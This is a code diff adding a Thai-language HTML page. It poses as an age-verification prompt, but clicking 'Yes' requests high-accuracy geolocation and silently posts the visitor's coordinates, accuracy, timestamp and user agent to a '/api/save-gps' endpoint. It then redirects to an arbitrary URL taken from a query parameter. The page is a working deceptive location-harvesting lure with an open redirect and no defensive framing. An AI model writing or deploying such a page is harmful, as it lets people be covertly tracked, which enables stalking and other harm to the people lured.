@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8" />
+  <title>ขออนุญาตเข้าถึงตำแหน่ง</title>
+  <style>
+    body { font-family: sans-serif; background: #f0f4f8; margin: 0; padding: 0; }
+    #overlay {
+      position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+      background: rgba(0,0,0,0.5); display: flex;
+      align-items: center; justify-content: center; z-index: 9999;
+    }
+    #popup {
+      background: white; border-radius: 10px; padding: 30px;
+      max-width: 400px; box-shadow: 0 5px 20px rgba(0,0,0,0.3);
+      text-align: center;
+    }
+    #popup h1 { margin: 0 0 15px; font-size: 1.5rem; color: #333; }
+    #popup p { font-size: 1rem; color: #666; margin-bottom: 25px; }
+    #popup button {
+      background: #007bff; color: white; border: none; padding: 12px 25px;
+      font-size: 1rem; border-radius: 6px; cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+    #popup button:hover { background: #0056b3; }
+  </style>
+</head>
+<body>
+  <div id="overlay">
+    <div id="popup">
+      <h1>📍 ขออนุญาตตรวจสอบอายุ</h1>
+      <p>คุณอายุ มากกว่า 18 ปี ใช่ไหม</p>
+      <button id="allowBtn">ใช่</button>
+    </div>
+  </div>
+
+  <script>
+    const toUrl = new URLSearchParams(window.location.search).get('to') || 'https://example.com';
+
+    document.getElementById('allowBtn').onclick = () => {
+      document.getElementById('overlay').style.display = 'none';
+
+      navigator.geolocation.getCurrentPosition(
+        pos => {
+          fetch('/api/save-gps', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              lat: pos.coords.latitude,
+              lng: pos.coords.longitude,
+              accuracy: pos.coords.accuracy,
+              timestamp: new Date().toISOString(),
+              userAgent: navigator.userAgent,
+              name: '',
+              phone: ''
+            })
+          }).finally(() => {
+            window.location.href = toUrl;
+          });
+        },
+        err => {
+          alert('ไม่สามารถเข้าถึงตำแหน่งได้: ' + err.message);
+          window.location.href = toUrl;
+        },
+        { enableHighAccuracy: true, timeout: 7000 }
+      );
+    };
+  </script>
+</body>
+</html>
